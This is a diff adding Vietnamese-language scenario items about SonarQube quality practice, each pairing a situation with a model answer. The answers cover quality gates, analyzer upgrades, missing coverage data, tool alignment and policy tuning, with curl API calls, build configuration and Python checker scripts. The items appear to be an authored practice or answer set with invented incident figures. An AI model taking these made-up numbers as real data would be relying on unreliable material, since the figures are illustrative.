+                      -Dsonar.host.url=https://sonarqube.internal \
+                      -Dsonar.projectKey="monorepo-${{ matrix.service }}" \
+                      -Dsonar.pullrequest.key="${{ github.event.pull_request.number }}" \
+                      -Dsonar.pullrequest.branch="${{ github.head_ref }}" \
+                      -Dsonar.pullrequest.base="${{ github.base_ref }}" \
+                      -Dsonar.qualitygate.wait=true
+          ```
+
+          ```bash
+          # 3. Gan Quality Gate phan tang cho tung project con trong Monorepo
+          curl -sS -u "${SONAR_TOKEN}:" -X POST "https://sonarqube.internal/api/qualitygates/select" \
+            -d "projectKey=monorepo-checkout-v2" -d "gateName=Strict-Core-Service-Gate"
+          curl -sS -u "${SONAR_TOKEN}:" -X POST "https://sonarqube.internal/api/qualitygates/select" \
+            -d "projectKey=monorepo-legacy-ledger" -d "gateName=Clean-As-You-Code-Legacy"
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Kiểm chứng độc lập Quality Gate và kết quả quét theo từng service:**
+            ```bash
+            curl -sS -u "${SONAR_TOKEN}:" \
+              "https://sonarqube.internal/api/qualitygates/get_by_project?project=monorepo-checkout-v2"
+            curl -sS -u "${SONAR_TOKEN}:" \
+              "https://sonarqube.internal/api/qualitygates/get_by_project?project=monorepo-legacy-ledger"
+            ```
+          - **Case biên thực hành:**
+            1. Trường hợp PR sửa đồng thời một thư viện dùng chung `libs/common-money` và `services/checkout-v2`: mở rộng bước `detect-changed-services` để kích hoạt quét cả `libs/common-money` lẫn các service phụ thuộc trực tiếp vào nó.
+            2. Đặt lộ trình nâng cấp từng quý cho `legacy-ledger` để dần chuyển từ `Clean-As-You-Code-Legacy` sang ngưỡng chặt hơn khi nợ cũ giảm xuống.
+        readmeRelated:
+          anchorList: []
+      - index: 1
+        situation: "Nhóm đã cấu hình profile riêng cho Java nhưng sau khi nâng phiên bản plugin, một số rule đổi hành vi và tạo hàng loạt vấn đề mới; đội cần xác minh phiên bản, chính sách cập nhật và tác động lên đường chuẩn đo lường."
+        resolve: "Thử nghiệm nâng cấp plugin/analyzer trên môi trường staging hoặc chạy thử trên nhánh tách biệt trước khi áp dụng lên production, kiểm tra changelog các rule mới/cải tiến của phiên bản plugin, chốt lại Quality Profile có kiểm soát (hoặc thiết lập mốc New Code Period mới sau đợt nâng cấp lớn) để phân biệt issues phát sinh do nâng cấp công cụ với lỗi do mã mới của lập trình viên."
+        knowledge: "Nâng cấp phiên bản analyzer/rule engine có thể làm xuất hiện thêm issues trên mã cũ vốn không đổi (retroactive issue detection); cần kiểm soát chu kỳ nâng cấp và truyền thông rõ tác động lên baseline đo lường."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Đội nâng cấp phiên bản Java analyzer/SonarQube server (hoặc `sonar-maven-plugin` / SpotBugs plugin) trực tiếp trên production mà không chạy thử trước trên staging. Ở phiên bản mới, các rule sẵn có mở rộng phạm vi phát hiện (ví dụ phát hiện thêm null-flow xuyên phương thức) hoặc bổ sung rule mặc định vào profile cha `Sonar way`, tạo ra hàng trăm **retroactive issues** trên mã cũ không hề sửa đổi.
+          - **Phản ví dụ lỗi:** Ngay sau nâng cấp plugin cuối tuần, sáng thứ Hai hàng loạt nhánh đang mở bị đánh dấu thêm 95 issues "mới" (nhưng thực ra là dòng code cũ 2 năm trước vừa bị rule mới bắt), làm lệch toàn bộ đường chuẩn đo lường sprint và khiến lập trình viên bối rối tưởng commit của mình gây ra.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (Analyzer Upgrade Verification & Baseline Calibration Script)
+
+          ```bash
+          #!/usr/bin/env bash
+          # scripts/verify-analyzer-upgrade.sh
+          # Quy trinh kiem thu nang cap analyzer tren Staging truoc khi day len Production
+          set -euo pipefail
+
+          STAGING_SONAR="https://sonarqube-staging.internal"
+          PROD_SONAR="https://sonarqube.internal"
+          PROJECT_KEY="core-order-service"
+          PINNED_SHA=$(git rev-parse HEAD)
+
+          echo "1. Chup baseline issue count tren Production cho commit ${PINNED_SHA}:"
+          PROD_COUNT=$(curl -sS -u "${PROD_SONAR_TOKEN}:" \
+            "${PROD_SONAR}/api/issues/search?componentKeys=${PROJECT_KEY}&resolved=false&ps=1" \
+            | jq '.total')
+          echo "Production open issues = ${PROD_COUNT}"
+
+          echo "2. Quet cung commit ${PINNED_SHA} len Staging (phien ban plugin/analyzer moi):"
+          mvn test-compile sonar:sonar \
+            -Dsonar.host.url="${STAGING_SONAR}" \
+            -Dsonar.token="${STAGING_SONAR_TOKEN}" \
+            -Dsonar.projectKey="${PROJECT_KEY}" \
+            -Dsonar.branch.name="upgrade-dry-run" \
+            -Dsonar.scm.revision="${PINNED_SHA}"
+
+          STAGING_COUNT=$(curl -sS -u "${STAGING_SONAR_TOKEN}:" \
+            "${STAGING_SONAR}/api/issues/search?componentKeys=${PROJECT_KEY}&branch=upgrade-dry-run&resolved=false&ps=1" \
+            | jq '.total')
+          echo "Staging open issues = ${STAGING_COUNT} (Delta do nang cap plugin = $((STAGING_COUNT - PROD_COUNT)))"
+
+          echo "3. Thong ke top rule tao ra su chenh lech tren Staging:"
+          curl -sS -u "${STAGING_SONAR_TOKEN}:" \
+            "${STAGING_SONAR}/api/issues/search?componentKeys=${PROJECT_KEY}&branch=upgrade-dry-run&resolved=false&facets=rules&ps=1" \
+            | jq '.facets[] | select(.property=="rules") | .values[:10]'
+          ```
+
+          ```yaml
+          # docs/analyzer-upgrade-policy.yml
+          upgrade_governance:
+            version_pinning:
+              # Luon ghim phien ban plugin trong pom.xml (khong dung LATEST/RELEASE)
+              sonar_maven_plugin: "4.0.0.4121"
+            pre_upgrade_steps:
+              - "Chay verify-analyzer-upgrade.sh tren Staging de do delta issues theo tung rule."
+              - "Review changelog rule moi/doi hanh vi; tat hoac de INFO rule gay nhieu qua lon trong 1 sprint."
+            post_upgrade_steps:
+              - "Ghi nhan su kien 'Analyzer Upgrade vX.Y' len Project Activity."
+              - "Dat lai moc New Code Period (vd: SPECIFIC_ANALYSIS hoac phien ban moi) neu delta anh huong den PR."
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Chạy kiểm chứng trên môi trường Staging và gắn event phân biệt đường chuẩn:**
+            ```bash
+            bash scripts/verify-analyzer-upgrade.sh
+            # Tao event danh dau thoi diem nang cap tren timeline du an de nhom doc bieu do khong hieu nham:
+            curl -sS -u "${SONAR_TOKEN}:" -X POST "https://sonarqube.internal/api/project_analyses/create_event" \
+              -d "analysis=${LATEST_ANALYSIS_ID}" -d "category=OTHER" -d "name=Java-Analyzer-Upgrade-v8.x"
+            ```
+          - **Case biên thực hành:**
+            1. Thử tình huống trong `pom.xml` chưa ghim `<version>` cho `sonar-maven-plugin`: chạy `mvn help:effective-pom` để xác nhận phiên bản thực tế đang bị trôi và tiến hành ghim cứng trong `<pluginManagement>`.
+            2. Nếu một rule nâng cấp phát hiện đúng hàng loạt bug thật (như `java:S2095` cải tiến flow tracking), chuyển các issue đó thành một Epic nợ kỹ thuật riêng thay vì để chặn đột ngột toàn bộ PR đang chạy.
+        readmeRelated:
+          anchorList: []
+      - index: 2
+        situation: "Một pull request liên quan sửa lỗi sản xuất được đánh giá xanh, dù công cụ phân tích không nhận báo cáo coverage do đường dẫn thay đổi; reviewer cần đánh giá độ tin cậy của kết luận pass khi dữ liệu đầu vào bị thiếu."
+        resolve: "Không mặc định tin kết luận Quality Gate xanh khi dữ liệu coverage không hiện diện (hiển thị `-` hoặc `0` bất thường); cấu hình CI kiểm tra tồn tại tệp `jacoco.xml` và không rỗng trước bước quét (fail build ngay nếu thiếu báo cáo test), đồng thời yêu cầu reviewer kiểm tra trực tiếp mục `Coverage on New Code` có số liệu thực sự trước khi duyệt merge."
+        knowledge: "Một số cấu hình Quality Gate không tự động báo lỗi khi thiếu tệp báo cáo đầu vào hoặc bỏ qua điều kiện coverage nếu không xác định được dữ liệu đo; kết luận pass chỉ đáng tin khi đã xác minh tính đầy đủ của bằng chứng đầu vào."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Đường dẫn báo cáo coverage bị đổi (ví dụ chuyển module từ `core/` sang `services/core/`, hoặc nâng cấp Gradle plugin đổi thư mục output XML) nhưng thuộc tính `sonar.coverage.jacoco.xmlReportPaths` vẫn giữ đường dẫn cũ. Khi không nhận được báo cáo coverage (hoặc số dòng thay đổi rơi vào ngưỡng đặc biệt khiến `new_coverage` không có dữ liệu tính toán / hiển thị `-`), hệ thống chỉ in cảnh báo `INFO` ở log và vẫn trả Quality Gate = `OK` (Xanh) dựa trên các điều kiện còn lại!
+          - **Phản ví dụ lỗi:** PR sửa lỗi thanh toán sản xuất thêm 35 dòng code mới nhưng không chạy/không nộp được báo cáo coverage. Dashboard PR hiển thị `Quality Gate: Passed` với ô `Coverage on New Code: -` (không có dữ liệu). Reviewer chỉ nhìn dấu tích xanh trên GitHub mà duyệt merge, dẫn tới mã sửa lỗi nóng không hề được test kiểm chứng.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (Evidence Completeness Gate Verifier)
+
+          Script Python kiểm chứng hai lớp: (1) xác minh tệp `jacoco.xml` thực sự tồn tại và chứa dữ liệu `<counter type="LINE"/>` hợp lệ trước khi quét, và (2) truy vấn API sau khi quét để **chặn merge nếu `new_lines_to_cover > 0` mà `new_coverage` bị thiếu (`None`) hoặc `0.0%` bất thường**:
+
+          ```python
+          #!/usr/bin/env python3
+          # scripts/verify_gate_evidence.py - Chan ket luan 'Pass ao' khi thieu du lieu coverage dau vao
+          import os
+          import sys
+          import xml.etree.ElementTree as ET
+
+          def verify_local_jacoco_xml(xml_path: str) -> int:
+              if not os.path.isfile(xml_path) or os.path.getsize(xml_path) == 0:
+                  raise RuntimeError(f"Thieu hoac rong tep bao cao coverage: {xml_path}")
+              tree = ET.parse(xml_path)
+              root = tree.getroot()
+              # Dam bao tep XML co du lieu do luong thuc te (khong phai XML rong)
+              counters = root.findall("./counter[@type='LINE']")
+              covered = sum(int(c.attrib.get("covered", "0")) for c in counters)
+              missed = sum(int(c.attrib.get("missed", "0")) for c in counters)
+              if covered + missed == 0:
+                  raise RuntimeError(f"Bao cao JaCoCo khong co bat ky dong thuc thi nao: {xml_path}")
+              return covered
+
+          def verify_sonar_pr_evidence(measures: dict, quality_gate_status: str) -> tuple[bool, str]:
+              if quality_gate_status != "OK":
+                  return False, f"Quality Gate khong dat: {quality_gate_status}"
+
+              new_lines_to_cover = int(measures.get("new_lines_to_cover", 0))
+              raw_new_cov = measures.get("new_coverage")
+              if new_lines_to_cover > 0 and (raw_new_cov is None or raw_new_cov == "" or raw_new_cov == "-"):
+                  return False, (
+                      f"PASS KHONG TIN CAY: PR co {new_lines_to_cover} dong can phu test "
+                      "nhung 'new_coverage' bi thieu du lieu!"
+                  )
+              return True, f"Evidence verified: new_lines_to_cover={new_lines_to_cover}, new_coverage={raw_new_cov}%"
+
+          if __name__ == "__main__":
+              # Mo phong PR sua loi san xuat co 35 dong thay doi nhung thieu du lieu new_coverage -> phai CHAN!
+              ok, msg = verify_sonar_pr_evidence({"new_lines_to_cover": "35", "new_coverage": None}, "OK")
+              print(msg)
+              assert ok is False
+
+              # Truong hop hop le: co du lieu do luong that su
+              ok2, msg2 = verify_sonar_pr_evidence({"new_lines_to_cover": "35", "new_coverage": "88.5"}, "OK")
+              print(msg2)
+              assert ok2 is True
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Chạy kiểm chứng evidence checker và tích hợp bước fail-fast vào CI:**
+            ```bash
+            python3 scripts/verify_gate_evidence.py
+            # Truy van truc tiep bang chung cua PR truoc khi approve merge:
+            curl -sS -u "${SONAR_TOKEN}:" \
+              "https://sonarqube.internal/api/measures/component?component=checkout&pullRequest=512&metricKeys=new_coverage,new_lines_to_cover,new_uncovered_lines"
+            ```
+          - **Case biên thực hành:**
+            1. Trường hợp PR chỉ sửa file cấu hình/tài liệu (`README.md`, `application.yml`): `new_lines_to_cover == 0` thì `new_coverage` có thể là `-` hợp lệ; script phải phân biệt được `new_lines_to_cover == 0` (hợp lệ) với `new_lines_to_cover > 0` mà thiếu coverage (nguy hiểm).
+            2. Bổ sung vào PR Review Template một ô kiểm tra bắt buộc: `[ ] Đã xác nhận Coverage on New Code hiển thị phần trăm thực tế (không phải '-' hoặc 0% do lỗi đường dẫn báo cáo)`.
+        readmeRelated:
+          anchorList: []
+      - index: 3
+        situation: "Đội phát triển áp dụng nhiều công cụ chất lượng độc lập trong IDE, pre-commit, CI và máy chủ phân tích, mỗi công cụ trả kết quả khác nhau; thành viên mất thời gian sửa cùng vấn đề theo các chuẩn xung đột."
+        resolve: "Thiết lập một nguồn chân lý duy nhất (Single Source of Truth) cho quy chuẩn mã: dùng Connected Mode trong IDE (như SonarLint kết nối trực tiếp tới Quality Profile trên máy chủ), phân định rõ vai trò từng công cụ (ví dụ Spotless/Checkstyle chỉ lo format/imports, máy chủ phân tích lo bug/security/complexity/coverage), và chia sẻ cùng tệp cấu hình định dạng/lint trong Git."
+        knowledge: "Sự lệch pha quy tắc giữa IDE cục bộ, pre-commit hook và CI tạo ra ma sát quy trình và sửa đi sửa lại; đồng bộ cấu hình từ máy chủ phân tích xuống IDE giúp phát hiện đúng chuẩn ngay lúc gõ code."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** IDE dùng formatter mặc định của IntelliJ (thụt lề 4 spaces, wildcard import `import java.util.*;`), pre-commit hook chạy Google Java Format (2 spaces, cấm wildcard import), còn CI chạy SonarQube với rule `java:S1128` / `Checkstyle` cấu hình khác hẳn. Ngoài ra, SonarLint trong IDE chạy ở chế độ standalone với bộ rule mặc định khác với Quality Profile tùy biến trên server.
+          - **Phản ví dụ lỗi:** Lập trình viên nhấn `Ctrl+Alt+L` trong IDE -> commit bị pre-commit hook format lại ngược chiều -> đẩy lên CI lại nhận cảnh báo từ máy chủ phân tích về quy tắc không xuất hiện trong IDE, mất 3 vòng push-fix cho một thay đổi nhỏ.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (Single Source of Truth: Connected Mode + Tool Boundary Matrix)
+
+          ```json
+          // 1. .sonarlint/connectedMode.json - Luu trong Git de dong bo IDE voi Quality Profile tren Server
+          {
+            "sonarQubeUri": "https://sonarqube.internal",
+            "projectKey": "order-platform-java"
+          }
+          ```
+
+          ```xml
+          <!-- 2. pom.xml - Phan dinh trach nhiem ro rang: Spotless lo format/imports, SonarQube lo bug/security/complexity -->
+          <build>
+            <plugins>
+              <plugin>
+                <groupId>com.diffplug.spotless</groupId>
+                <artifactId>spotless-maven-plugin</artifactId>
+                <version>2.43.0</version>
+                <configuration>
+                  <java>
+                    <!-- Dung duy nhat 1 file chuan hoa trong Git (.config/eclipse-formatter.xml hoac palantirJavaFormat) -->
+                    <palantirJavaFormat>
+                      <version>2.50.0</version>
+                    </palantirJavaFormat>
+                    <removeUnusedImports />
+                    <trimTrailingWhitespace />
+                    <endWithNewline />
+                  </java>
+                </configuration>
+              </plugin>
+            </plugins>
+          </build>
+          ```
+
+          ```yaml
+          # 3. docs/tool-responsibility-matrix.yml - Phan tach khong chong cheo giua IDE, Pre-commit va CI
+          toolchain_single_source_of_truth:
+            formatting_and_imports:
+              owner_tool: "Spotless (cau hinh trong pom.xml)"
+              ide_integration: "Spotless plugin / .editorconfig (khong tu chinh tay khac nhau)"
+              pre_commit: "mvn spotless:check"
+              sonarqube_rule_overlap: "TAT cac rule pure-formatting tuong ung trong Sonar Profile de tranh xung dot"
+
+            bugs_security_complexity_coverage:
+              owner_tool: "SonarQube Quality Profile (Server = Single Source of Truth)"
+              ide_integration: "SonarLint Connected Mode (.sonarlint/connectedMode.json)"
+              ci_gate: "mvn clean verify sonar:sonar -Dsonar.qualitygate.wait=true"
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Kiểm chứng đồng bộ cục bộ trước khi push code:**
+            ```bash
+            # 1. Tu dong format dung chuan duy nhat cua CI:
+            mvn spotless:apply
+            # 2. Kiem tra dung lenh pre-commit / CI se chay:
+            mvn spotless:check test
+            ```
+            Và trong IntelliJ/VS Code, mở tab SonarLint Connected Mode xác nhận dòng trạng thái `Bound to project 'order-platform-java' on https://sonarqube.internal` (tải cùng danh sách rule đang kích hoạt trên server).
+          - **Case biên thực hành:**
+            1. Thử tắt một rule trên Quality Profile của server (ví dụ `java:S1135`): xác nhận sau khi bấm *Update project binding* trong SonarLint, cảnh báo biến mất đồng thời trên IDE lẫn CI mà không cần sửa file cấu hình máy cá nhân.
+            2. Chạy pre-commit hook qua `mvn spotless:check` (chế độ chỉ kiểm tra nhanh) thay vì `spotless:apply` tự sửa âm thầm khi commit để tránh tạo diff ngoài ý muốn trong staging area.
+        readmeRelated:
+          anchorList: []
+      - index: 4
+        situation: "Sau một quý vận hành continuous inspection, số lần gate pass tăng nhưng lỗi bảo trì và thời gian khắc phục sự cố không giảm; lãnh đạo muốn kết hợp số liệu review, defects và chỉ số mã mới để điều chỉnh chính sách chất lượng."
+        resolve: "Thực hiện đối chiếu đa chiều theo bằng chứng thực tế: phân tích nguyên nhân gốc rễ các lỗi production/sự cố vừa qua xem chúng thuộc loại nào (thiếu test tích hợp, thiếu kiểm tra nhánh biên, độ phức tạp cao hay lỗi thiết kế kiến trúc), từ đó điều chỉnh Quality Profile (bật rule liên quan, tắt rule vô ích), bổ sung điều kiện kiểm tra Branch Coverage/test chất lượng trên New Code và cải thiện checklist review đồng nghiệp."
+        knowledge: "Mục tiêu của Continuous Inspection là giảm thiểu lỗi thực tế và chi phí bảo trì chứ không phải tối ưu hóa tỷ lệ gate pass hình thức; chính sách chất lượng cần được hiệu chỉnh lặp lại dựa trên dữ liệu sự cố sản xuất (defect escape rate) và hiệu quả review."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Nhóm xem **Gate Pass Rate = 96%** là dấu hiệu thành công mà không đối chiếu với dữ liệu sự cố thực tế (**Production Defects / MTTR / Change Failure Rate**). Nguyên nhân phổ biến là Quality Gate đặt quá dễ ở khía cạnh logic/kiểm thử (ví dụ chỉ đo Line Coverage 70% chứ không đo Branch Coverage, không giới hạn Cognitive Complexity trên New Code, hoặc PR review duyệt qua loa vì thấy Gate xanh).
+          - **Phản ví dụ lỗi:** Trong quý vừa qua có 14 lỗi production P1/P2 (tăng so với 11 lỗi quý trước) dù tỷ lệ đạt Quality Gate tăng từ 78% lên 96%. Khi rà soát post-mortem mới phát hiện: 6 lỗi do thiếu test nhánh lỗi (`Branch Coverage` thấp dù `Line Coverage` cao), 5 lỗi do hàm điều phối quá phức tạp (chưa bật rule giới hạn `Cognitive Complexity`), và 3 lỗi do thiếu kiểm tra hợp đồng API/null ở ranh giới.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (Evidence-Driven Policy Calibration Script + Action Plan)
+
+          Script Python đối chiếu dữ liệu post-mortem sự cố production với cấu hình chính sách Continuous Inspection hiện hành để đề xuất điều chỉnh có bằng chứng:
+
+          ```python
+          #!/usr/bin/env python3
+          # scripts/evidence_policy_tuner.py - Doi chieu su co thuc te voi chinh sach Quality Gate & Profile
+          from collections import Counter
+
+          def calibrate_policy(escaped_defects: list[dict], current_gate: dict) -> list[str]:
+              causes = Counter(d["root_cause"] for d in escaped_defects)
+              total = len(escaped_defects)
+              recommendations = []
+
+              if causes["MISSED_EDGE_OR_FAILURE_BRANCH"] / total >= 0.30:
+                  if current_gate.get("branch_coverage_enforced") is False:
+                      recommendations.append(
+                          "1. [GATE] Chuyen tu chi nhin Line Coverage sang theo doi New Branch Coverage >= 75% "
+                          "va bat buoc test nhanh that bai trong PR checklist."
+                      )
+              if causes["HIGH_COGNITIVE_COMPLEXITY"] / total >= 0.25:
+                  recommendations.append(
+                      "2. [PROFILE] Ha nguong canh bao java:S3776 (Cognitive Complexity) xuong 12-15 "
+                      "va bat buoc tach ham/Strategy cho file hotspot co churn cao."
+                  )
+              if causes["NULL_OR_CONTRACT_BOUNDARY"] / total >= 0.20:
+                  recommendations.append(
+                      "3. [PROFILE + REVIEW] Kich hoat rule kiem tra nullability/Optional (java:S2259, java:S3655) "
+                      "va yeu cau reviewer kiem tra bang chung xac thuc du lieu dau vao."
+                  )
+              if current_gate.get("gate_pass_rate", 0) > 0.90 and total > 10:
+                  recommendations.append(
+                      "4. [CALIBRATION] Gate pass > 90% nhung defect escape van cao -> Gate dang qua long hoac thieu rule dung muc tieu."
+                  )
+              return recommendations
+
+          if __name__ == "__main__":
+              q2_defects = [
+                  {"id": "INC-101", "root_cause": "MISSED_EDGE_OR_FAILURE_BRANCH"},
+                  {"id": "INC-102", "root_cause": "MISSED_EDGE_OR_FAILURE_BRANCH"},
+                  {"id": "INC-103", "root_cause": "MISSED_EDGE_OR_FAILURE_BRANCH"},
+                  {"id": "INC-104", "root_cause": "MISSED_EDGE_OR_FAILURE_BRANCH"},
+                  {"id": "INC-105", "root_cause": "HIGH_COGNITIVE_COMPLEXITY"},
+                  {"id": "INC-106", "root_cause": "HIGH_COGNITIVE_COMPLEXITY"},
+                  {"id": "INC-107", "root_cause": "HIGH_COGNITIVE_COMPLEXITY"},
+                  {"id": "INC-108", "root_cause": "NULL_OR_CONTRACT_BOUNDARY"},
+                  {"id": "INC-109", "root_cause": "NULL_OR_CONTRACT_BOUNDARY"},
+                  {"id": "INC-110", "root_cause": "NULL_OR_CONTRACT_BOUNDARY"},
+                  {"id": "INC-111", "root_cause": "MISSED_EDGE_OR_FAILURE_BRANCH"},
+              ]
+              current = {"gate_pass_rate": 0.96, "branch_coverage_enforced": False}
+              recs = calibrate_policy(q2_defects, current)
+              for r in recs:
+                  print(r)
+              assert len(recs) == 4
+          ```
+
+          ```yaml
+          # docs/quarterly-quality-calibration.yml - Chu ky hieu chinh hang quy theo bang chung
+          quarterly_calibration_loop:
+            inputs:
+              - "Post-mortem production defects (phan loai root cause + file hotspot)"
+              - "Thoi gian review PR trung binh & ty le loi bi bat trong code review vs lot ra prod"
+              - "Chi so New Code: new_branch_coverage, new_cognitive_complexity, new_duplicated_lines_density"
+            actions:
+              - "Tat cac rule co >40% false-positive / khong ngan duoc bat ky defect nao"
+              - "Bo sung rule/mutation testing cho cac luong giao dich co defect escape lap lai"
+              - "Do hieu qua sau 1 quy bang Defect Escape Rate va MTTR thay vi chi dem Gate Pass Rate"
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Chạy kiểm chứng phân tích đối chiếu cuối quý:**
+            ```bash
+            python3 scripts/evidence_policy_tuner.py
+            ```
+          - **Case biên thực hành:**
+            1. Trường hợp số lượng sự cố tập trung vào lỗi tích hợp/cấu hình môi trường chứ không nằm ở mã Java đơn lẻ: không nhồi nhét thêm rule cú pháp vào Sonar Profile mà chuyển đầu tư sang contract test, integration test trên CI và kiểm tra cấu hình (`helm lint` / `kubeval` / schema test).
+            2. Thiết lập dashboard theo dõi song song 2 đường: `New Branch Coverage` (đầu vào) và `Escaped Defects per 100 PRs` (đầu ra thực tế) sau mỗi đợt hiệu chỉnh chính sách.
+        readmeRelated:
+          anchorList: []
